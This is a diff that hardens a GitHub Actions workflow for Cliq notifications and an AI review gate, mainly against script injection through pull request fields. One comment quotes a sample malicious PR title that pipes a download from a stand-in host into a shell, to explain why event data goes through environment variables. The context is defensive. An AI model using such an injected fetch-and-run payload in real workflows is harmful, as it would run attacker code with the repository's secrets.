@@ -1,0 +1,328 @@
+diff --git a/.github/workflows/blank.yml b/.github/workflows/blank.yml
+index 2e33bdb..0dd7499 100644
+--- a/.github/workflows/blank.yml
++++ b/.github/workflows/blank.yml
+@@ -306,4 +306,7 @@ jobs:
+           PR_BASE_SHA: ${{ github.event.pull_request.base.sha }}
+           AI_REVIEW_CHECK_NAME: AI Review Gate
++          # Passed through the environment, never pasted into the script: the endpoint carries the webhook key.
++          RESOLVED_ENDPOINT: ${{ steps.prepare-cliq-endpoint.outputs.resolved-endpoint }}
++          RESOLVED_ENDPOINT_PREVIEW: ${{ steps.prepare-cliq-endpoint.outputs.resolved-endpoint-preview }}
+         run: |
+           echo "Debug: event_name=$GITHUB_EVENT_NAME"
+@@ -317,6 +320,6 @@ jobs:
+             echo "Debug: cliq_bot_unique_name_present=false"
+           fi
+-          echo "Debug: cliq_endpoint_preview=${{ steps.prepare-cliq-endpoint.outputs.resolved-endpoint-preview }}"
+-          if [[ "${{ steps.prepare-cliq-endpoint.outputs.resolved-endpoint }}" == *"bot_unique_name="* ]]; then
++          echo "Debug: cliq_endpoint_preview=$RESOLVED_ENDPOINT_PREVIEW"
++          if [[ "$RESOLVED_ENDPOINT" == *"bot_unique_name="* ]]; then
+             echo "Debug: cliq_endpoint_has_bot_unique_name=true"
+           else
+@@ -339,5 +342,7 @@ jobs:
+ 
+       - name: Debug GitHub project lookup
+-        if: ${{ github.event_name == 'pull_request_target' }}
++        # Only when PR thread reuse via a GitHub Project is switched on (CLIQ_THREAD_STORAGE_MODE=project): otherwise
++        # PROJECT_NUMBER / PROJECT_TOKEN are normally unset and this would only send broken requests.
++        if: ${{ github.event_name == 'pull_request_target' && env.CLIQ_THREAD_STORAGE_MODE == 'project' }}
+         shell: bash
+         env:
+@@ -345,4 +350,6 @@ jobs:
+           PROJECT_TOKEN: ${{ secrets.PROJECT_TOKEN }}
+           GITHUB_PROJECT_OWNER: ${{ github.repository_owner }}
++          # "User" or "Organization", straight from the event payload (no extra, rate-limited API call).
++          OWNER_TYPE: ${{ github.event.repository.owner.type }}
+           PROJECT_NUMBER: ${{ vars.PROJECT_NUMBER }}
+         run: |
+@@ -354,5 +361,15 @@ jobs:
+           echo "DebugLookup: owner=$owner number=$number"
+ 
+-          owner_type=$(curl -sS "https://api.github.com/users/$owner" | sed -n 's/.*"type":"\([^"]*\)".*/\1/p' | head -n 1)
++          if [[ ! "$number" =~ ^[0-9]+$ ]]; then
++            echo "::warning::PROJECT_NUMBER must be a whole number (got '$number'). Skipping project lookup."
++            exit 0
++          fi
++
++          owner_type="$OWNER_TYPE"
++          if [[ -z "$owner_type" ]]; then
++            # Authenticated, and parsed as JSON: the API pretty-prints ("type": "User"), so a sed over the raw
++            # text never matched, and unauthenticated calls from shared runner addresses are rate limited.
++            owner_type=$(curl -sS -H "Authorization: Bearer $PROJECT_TOKEN" "https://api.github.com/users/$owner" | jq -r '.type // empty')
++          fi
+           if [[ -z "$owner_type" ]]; then
+             owner_type="Unknown"
+@@ -361,31 +378,23 @@ jobs:
+ 
+           if [[ "$owner_type" == "Organization" ]]; then
+-            query_org='{"query":"query($owner:String!,$projectNumber:Int!){organization(login:$owner){login projectV2(number:$projectNumber){id title number}}}","variables":{"owner":"'"$owner"'","projectNumber":'"$number"'}}'
+-            org_status=$(curl -sS -o /tmp/org_lookup.json -w "%{http_code}" \
+-              -X POST https://api.github.com/graphql \
+-              -H "Authorization: Bearer $PROJECT_TOKEN" \
+-              -H "Content-Type: application/json" \
+-              -d "$query_org")
+-            echo "DebugLookup: org_query_status=$org_status"
+-            tr -d '\n' </tmp/org_lookup.json | sed 's/.\{900\}$/.../;q'
+-            echo
+-            echo "DebugLookup: user_query_skipped (owner is Organization)"
++            root="organization"
+           else
+-            query_user='{"query":"query($owner:String!,$projectNumber:Int!){user(login:$owner){login projectV2(number:$projectNumber){id title number}}}","variables":{"owner":"'"$owner"'","projectNumber":'"$number"'}}'
+-            user_status=$(curl -sS -o /tmp/user_lookup.json -w "%{http_code}" \
+-              -X POST https://api.github.com/graphql \
+-              -H "Authorization: Bearer $PROJECT_TOKEN" \
+-              -H "Content-Type: application/json" \
+-              -d "$query_user")
+-            echo "DebugLookup: user_query_status=$user_status"
+-            tr -d '\n' </tmp/user_lookup.json | sed 's/.\{900\}$/.../;q'
+-            echo
+-            echo "DebugLookup: org_query_skipped (owner is User)"
++            root="user"
+           fi
++          query="query(\$owner:String!,\$projectNumber:Int!){$root(login:\$owner){login projectV2(number:\$projectNumber){id title number}}}"
++          payload=$(jq -nc --arg q "$query" --arg owner "$owner" --argjson n "$number" '{query: $q, variables: {owner: $owner, projectNumber: $n}}')
++          status=$(curl -sS -o /tmp/project_lookup.json -w "%{http_code}" \
++            -X POST https://api.github.com/graphql \
++            -H "Authorization: Bearer $PROJECT_TOKEN" \
++            -H "Content-Type: application/json" \
++            -d "$payload")
++          echo "DebugLookup: ${root}_query_status=$status"
++          tr -d '\n' </tmp/project_lookup.json | cut -c1-900
++          echo
+ 
+           echo "DebugLookup: id_query_skipped (auto mode uses owner+number)"
+ 
+       - name: Ensure PR is in Project table
+-        if: ${{ github.event_name == 'pull_request_target' }}
++        if: ${{ github.event_name == 'pull_request_target' && env.CLIQ_THREAD_STORAGE_MODE == 'project' }}
+         shell: bash
+         env:
+@@ -393,4 +402,5 @@ jobs:
+           PROJECT_TOKEN: ${{ secrets.PROJECT_TOKEN }}
+           GITHUB_PROJECT_OWNER: ${{ github.repository_owner }}
++          OWNER_TYPE: ${{ github.event.repository.owner.type }}
+           PROJECT_NUMBER: ${{ vars.PROJECT_NUMBER }}
+           PR_NUMBER: ${{ github.event.pull_request.number }}
+@@ -402,21 +412,30 @@ jobs:
+           repo="$REPO_NAME"
+ 
+-          owner_type=$(curl -sS "https://api.github.com/users/$owner" | sed -n 's/.*"type":"\([^"]*\)".*/\1/p' | head -n 1)
++          if [[ ! "$number" =~ ^[0-9]+$ ]]; then
++            echo "::warning::PROJECT_NUMBER must be a whole number (got '$number'). Skipping project pre-insert."
++            exit 0
++          fi
++
++          owner_type="$OWNER_TYPE"
++          if [[ -z "$owner_type" ]]; then
++            owner_type=$(curl -sS -H "Authorization: Bearer $PROJECT_TOKEN" "https://api.github.com/users/$owner" | jq -r '.type // empty')
++          fi
+ 
+           if [[ "$owner_type" == "Organization" ]]; then
+-            project_query='{"query":"query($owner:String!,$projectNumber:Int!){organization(login:$owner){projectV2(number:$projectNumber){id}}}","variables":{"owner":"'"$owner"'","projectNumber":'"$number"'}}'
++            root="organization"
+           else
+-            project_query='{"query":"query($owner:String!,$projectNumber:Int!){user(login:$owner){projectV2(number:$projectNumber){id}}}","variables":{"owner":"'"$owner"'","projectNumber":'"$number"'}}'
++            root="user"
+           fi
+ 
+-          project_body=$(curl -sS -X POST https://api.github.com/graphql \
+-            -H "Authorization: Bearer $PROJECT_TOKEN" \
+-            -H "Content-Type: application/json" \
+-            -d "$project_query")
++          graphql() {
++            curl -sS -X POST https://api.github.com/graphql \
++              -H "Authorization: Bearer $PROJECT_TOKEN" \
++              -H "Content-Type: application/json" \
++              -d "$1"
++          }
+ 
+-          project_id=$(echo "$project_body" | sed -n 's/.*"projectV2":{\"id\":\"\([^\"]*\)\"}.*/\1/p')
+-          if [[ -z "$project_id" ]]; then
+-            project_id=$(echo "$project_body" | sed -n 's/.*"projectV2":{"id":"\([^"]*\)"}.*/\1/p')
+-          fi
++          project_query="query(\$owner:String!,\$projectNumber:Int!){$root(login:\$owner){projectV2(number:\$projectNumber){id}}}"
++          project_body=$(graphql "$(jq -nc --arg q "$project_query" --arg owner "$owner" --argjson n "$number" '{query: $q, variables: {owner: $owner, projectNumber: $n}}')")
++          project_id=$(printf '%s' "$project_body" | jq -r --arg root "$root" '.data[$root].projectV2.id // empty' 2>/dev/null)
+ 
+           if [[ -z "$project_id" ]]; then
+@@ -425,11 +444,7 @@ jobs:
+           fi
+ 
+-          pr_query='{"query":"query($owner:String!,$repo:String!,$prNumber:Int!){repository(owner:$owner,name:$repo){pullRequest(number:$prNumber){id}}}","variables":{"owner":"'"$owner"'","repo":"'"$repo"'","prNumber":'"$pr"'}}'
+-          pr_body=$(curl -sS -X POST https://api.github.com/graphql \
+-            -H "Authorization: Bearer $PROJECT_TOKEN" \
+-            -H "Content-Type: application/json" \
+-            -d "$pr_query")
+-
+-          pr_id=$(echo "$pr_body" | sed -n 's/.*"pullRequest":{"id":"\([^"]*\)"}.*/\1/p')
++          pr_query='query($owner:String!,$repo:String!,$prNumber:Int!){repository(owner:$owner,name:$repo){pullRequest(number:$prNumber){id}}}'
++          pr_body=$(graphql "$(jq -nc --arg q "$pr_query" --arg owner "$owner" --arg repo "$repo" --argjson n "$pr" '{query: $q, variables: {owner: $owner, repo: $repo, prNumber: $n}}')")
++          pr_id=$(printf '%s' "$pr_body" | jq -r '.data.repository.pullRequest.id // empty' 2>/dev/null)
+           if [[ -z "$pr_id" ]]; then
+             echo "::warning::PR node lookup failed. Skipping project pre-insert. Details: $pr_body"
+@@ -437,22 +452,17 @@ jobs:
+           fi
+ 
+-          existing_query='{"query":"query($prId:ID!){node(id:$prId){... on PullRequest{projectItems(first:100){nodes{project{id}}}}}}","variables":{"prId":"'"$pr_id"'"}}'
+-          existing_body=$(curl -sS -X POST https://api.github.com/graphql \
+-            -H "Authorization: Bearer $PROJECT_TOKEN" \
+-            -H "Content-Type: application/json" \
+-            -d "$existing_query")
++          existing_query='query($prId:ID!){node(id:$prId){... on PullRequest{projectItems(first:100){nodes{project{id}}}}}}'
++          existing_body=$(graphql "$(jq -nc --arg q "$existing_query" --arg id "$pr_id" '{query: $q, variables: {prId: $id}}')")
+ 
+-          if echo "$existing_body" | grep -q "$project_id"; then
++          # An exact match on the project id (a plain substring grep would also match a longer id that contains it).
++          if printf '%s' "$existing_body" | jq -e --arg p "$project_id" '[.data.node.projectItems.nodes[]?.project.id] | any(. == $p)' >/dev/null 2>&1; then
+             echo "PR already exists in project table."
+             exit 0
+           fi
+ 
+-          add_mutation='{"query":"mutation($projectId:ID!,$contentId:ID!){addProjectV2ItemById(input:{projectId:$projectId,contentId:$contentId}){item{id}}}","variables":{"projectId":"'"$project_id"'","contentId":"'"$pr_id"'"}}'
+-          add_body=$(curl -sS -X POST https://api.github.com/graphql \
+-            -H "Authorization: Bearer $PROJECT_TOKEN" \
+-            -H "Content-Type: application/json" \
+-            -d "$add_mutation")
++          add_mutation='mutation($projectId:ID!,$contentId:ID!){addProjectV2ItemById(input:{projectId:$projectId,contentId:$contentId}){item{id}}}'
++          add_body=$(graphql "$(jq -nc --arg q "$add_mutation" --arg p "$project_id" --arg c "$pr_id" '{query: $q, variables: {projectId: $p, contentId: $c}}')")
+ 
+-          if echo "$add_body" | grep -q '"errors"'; then
++          if printf '%s' "$add_body" | jq -e '.errors' >/dev/null 2>&1; then
+             echo "::warning::Failed adding PR to project table. Continuing without blocking merge. Details: $add_body"
+             exit 0
+@@ -518,8 +528,11 @@ jobs:
+         if: ${{ github.event_name == 'pull_request_target' }}
+         shell: bash
++        env:
++          # Empty when the fork the PR came from has been deleted, so compare against this repository instead of
++          # trusting the `fork` flag (which is also empty then and would let the write steps run and fail).
++          HEAD_REPO: ${{ github.event.pull_request.head.repo.full_name }}
+         run: |
+-          is_fork='${{ github.event.pull_request.head.repo.fork }}'
+-          if [[ "$is_fork" == "true" ]]; then
+-            echo "PR is from a forked repository. Skipping GitHub PR write actions because the default GITHUB_TOKEN cannot write to untrusted fork PRs."
++          if [[ "$HEAD_REPO" != "$GITHUB_REPOSITORY" ]]; then
++            echo "PR is from a forked (or deleted) repository. Skipping GitHub PR write actions because the default GITHUB_TOKEN cannot write to untrusted fork PRs."
+             echo "skip_write=true" >> "$GITHUB_OUTPUT"
+           else
+@@ -574,7 +587,7 @@ jobs:
+           if [[ -z "$AI_REVIEW_TOKEN" ]]; then
+             post_pr_comment "### :warning: AI Review Gate — Action Required
+-          AI review is **enabled** (\`AI_REVIEW_ENABLED: true\`) in \`CliqConnector.yml\`, but no \`AI_REVIEW_TOKEN\` secret has been configured.
++          AI review is **enabled** (the \`AI_REVIEW_ENABLED\` repository variable is \`true\`), but no \`AI_REVIEW_TOKEN\` secret is available to this workflow.
+ 
+-          **To fix:** add a repository/organization secret named \`AI_REVIEW_TOKEN\` containing a valid API key for the configured service (\`AI_REVIEW_SERVICE: $AI_REVIEW_SERVICE\`), or set \`AI_REVIEW_ENABLED: false\` in \`CliqConnector.yml\` if AI review is not needed."
++          **To fix:** add an environment secret named \`AI_REVIEW_TOKEN\` to the \`cliq-production\` environment (Settings -> Environments), containing a valid API key for the configured service (\`AI_REVIEW_SERVICE: $AI_REVIEW_SERVICE\`), or set the \`AI_REVIEW_ENABLED\` repository variable to \`false\` if AI review is not needed."
+             echo "::error::AI_REVIEW_TOKEN secret is missing/empty while AI_REVIEW_ENABLED=true."
+             exit 1
+@@ -588,5 +601,5 @@ jobs:
+             claude)
+               api_url="https://api.anthropic.com/v1/messages"
+-              default_model="claude-3-5-sonnet-latest"
++              default_model="claude-sonnet-4-5"
+               ;;
+             gemini)
+@@ -601,5 +614,5 @@ jobs:
+               # 2. Invalid/unsupported AI_REVIEW_SERVICE -> comment on PR and fail.
+               post_pr_comment "### :warning: AI Review Gate — Action Required
+-          \`AI_REVIEW_SERVICE: $AI_REVIEW_SERVICE\` in \`CliqConnector.yml\` is not a supported value.
++          The \`AI_REVIEW_SERVICE\` repository variable (\`$AI_REVIEW_SERVICE\`) is not a supported value.
+ 
+           **To fix:** set \`AI_REVIEW_SERVICE\` to one of: \`openai\`, \`claude\`, \`gemini\`."
+@@ -619,9 +632,20 @@ jobs:
+ 
+           # Empty AI_REVIEW_MODEL -> fall back to the provider's latest default model.
+-          model="${AI_REVIEW_MODEL:-$default_model}"
+-          if [[ -z "$(printf '%s' "$AI_REVIEW_MODEL" | xargs)" ]]; then
++          # Trimmed first: " gpt-4.1 " would otherwise be sent (and put into the Gemini URL) with its spaces.
++          model=$(printf '%s' "$AI_REVIEW_MODEL" | tr -d '\r' | sed -e 's/^[[:space:]]*//' -e 's/[[:space:]]*$//')
++          if [[ -z "$model" ]]; then
+             model="$default_model"
+           fi
+ 
++          # The model name becomes part of a URL path for Gemini, so only plain model-name characters are accepted.
++          if [[ ! "$model" =~ ^[A-Za-z0-9._:-]+$ ]]; then
++            post_pr_comment "### :warning: AI Review Gate — Action Required
++          The \`AI_REVIEW_MODEL\` repository variable (\`$model\`) contains characters that are not valid in a model name.
++
++          **To fix:** use only letters, digits, \`.\`, \`_\`, \`-\` and \`:\`, or leave it empty to use the default (\`$default_model\`)."
++            echo "::error::AI_REVIEW_MODEL '$model' is not a valid model name."
++            exit 1
++          fi
++
+           # Gemini's api_url must be built dynamically from the resolved model
+           # (user-supplied AI_REVIEW_MODEL if set, otherwise default_model above),
+@@ -637,16 +661,28 @@ jobs:
+         if: ${{ github.event_name == 'pull_request_target' }}
+         shell: bash
++        # Everything from the event goes through the environment: a PR title such as  "; curl evil.example | sh #
++        # pasted into the script text would run with this job's secrets (this is a pull_request_target workflow).
++        env:
++          EVENT_ACTION: ${{ github.event.action }}
++          PR_NUMBER: ${{ github.event.pull_request.number }}
++          PR_TITLE: ${{ github.event.pull_request.title }}
++          PR_URL: ${{ github.event.pull_request.html_url }}
++          PR_DIFF_URL: ${{ github.event.pull_request.diff_url }}
++          PR_BASE_SHA: ${{ github.event.pull_request.base.sha }}
++          PR_HEAD_SHA: ${{ github.event.pull_request.head.sha }}
++          TOKEN_PRESENT: ${{ secrets.GITHUB_TOKEN != '' }}
+         run: |
+-          echo "event_name=${{ github.event_name }}"
+-          echo "event_action=${{ github.event.action }}"
+-          echo "repository=${{ github.repository }}"
+-          echo "repo_owner=${{ github.repository_owner }}"
+-          echo "pr_number=${{ github.event.pull_request.number }}"
+-          echo "pr_title=${{ github.event.pull_request.title }}"
+-          echo "pr_url=${{ github.event.pull_request.html_url }}"
+-          echo "diff_url=${{ github.event.pull_request.diff_url }}"
+-          echo "base_sha=${{ github.event.pull_request.base.sha }}"
+-          echo "head_sha=${{ github.event.pull_request.head.sha }}"
+-          echo "token_present=${{ secrets.GITHUB_TOKEN != '' }}"
++          echo "event_name=$GITHUB_EVENT_NAME"
++          echo "event_action=$EVENT_ACTION"
++          echo "repository=$GITHUB_REPOSITORY"
++          echo "repo_owner=$GITHUB_REPOSITORY_OWNER"
++          echo "pr_number=$PR_NUMBER"
++          # A title can contain "::" workflow commands: print it on one line with control characters removed.
++          echo "pr_title=$(printf '%s' "$PR_TITLE" | tr -d '\000-\037')"
++          echo "pr_url=$PR_URL"
++          echo "diff_url=$PR_DIFF_URL"
++          echo "base_sha=$PR_BASE_SHA"
++          echo "head_sha=$PR_HEAD_SHA"
++          echo "token_present=$TOKEN_PRESENT"
+ 
+       - if: ${{ github.event_name == 'pull_request_target' && steps.fork-guard.outputs.skip_write != 'true' }}
+@@ -694,20 +730,24 @@ jobs:
+ 
+       - name: Comment PR on Cliq failure
+-        if: ${{ failure() && github.event_name == 'pull_request_target' && github.event.pull_request.number != '' && steps.fork-guard.outputs.skip_write != 'true' }}
++        if: ${{ failure() && github.event_name == 'pull_request_target' && steps.fork-guard.outputs.skip_write != 'true' }}
+         env:
+           GITHUB_TOKEN: ${{ github.token }}
++          PR_NUMBER: ${{ github.event.pull_request.number }}
++          RUN_URL: ${{ github.server_url }}/${{ github.repository }}/actions/runs/${{ github.run_id }}
+         run: |
+-          gh api repos/${{ github.repository }}/issues/${{ github.event.pull_request.number }}/comments \
+-            -f body='### ⚠️ Cliq notification failed
+-
+-          The workflow failed while posting to Cliq.
++          # failure() is true for ANY earlier step, so do not claim one specific cause (this used to always say
++          # "bot_not_member", even when the real problem was a missing token or a bad webhook URL).
++          body="### ⚠️ Cliq workflow failed
+ 
+-          Reason:
+-          - `bot_not_member`
++          A step of the \`Communicating with Cliq\` workflow failed, so the Cliq notification or the AI Review Gate may be missing for this pull request.
+ 
+-          Please verify the bot membership in the Cliq channel, bot configuration, and webhook/channel permissions.'
++          See the [workflow run]($RUN_URL) for the failing step. Common causes: the bot is not a member of the Cliq channel (\`bot_not_member\`), a missing or wrong \`ENDPOINT\` or \`AI_REVIEW_TOKEN\` secret, or invalid bot / webhook settings."
++          gh api "repos/$GITHUB_REPOSITORY/issues/$PR_NUMBER/comments" -f body="$body"
+ 
+       - name: Ensure AI Review Gate check is reported
+-        if: ${{ github.event_name == 'pull_request_target' && steps.fork-guard.outputs.skip_write != 'true' }}
++        # Only when AI review is enabled (with it off, "its checks are skipped entirely": this step used to wait a
++        # minute and then create a FAILING "AI Review Gate" check on every PR anyway), and also after an earlier
++        # step failed - otherwise a broken run leaves the required check missing instead of visibly failing.
++        if: ${{ !cancelled() && github.event_name == 'pull_request_target' && env.AI_REVIEW_ENABLED == 'true' && steps.fork-guard.outputs.skip_write != 'true' }}
+         shell: bash
+         env:
